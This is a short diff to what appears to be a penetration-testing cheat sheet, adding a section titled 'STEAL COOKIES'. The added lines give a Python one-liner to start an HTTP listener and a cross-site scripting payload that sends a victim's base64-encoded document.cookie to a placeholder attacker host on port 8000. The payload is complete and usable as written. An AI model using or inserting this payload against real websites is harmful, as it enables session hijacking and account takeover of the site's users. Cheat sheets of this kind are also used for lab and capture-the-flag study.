@@ -227,6 +227,16 @@ $ john new_folder
 https://www.kali.org/tools/john/
 
 ---
+STEAL COOKIES
+
+```
+python3 -m http.server 8000
+
+Burp HTTP Request:
+<script>var i=new Image(); i.src="http://{IP}:8000/?cookie="+btoa(document.cookie);</script>
+```
+
+---
 
 Base64 encode & decode
 
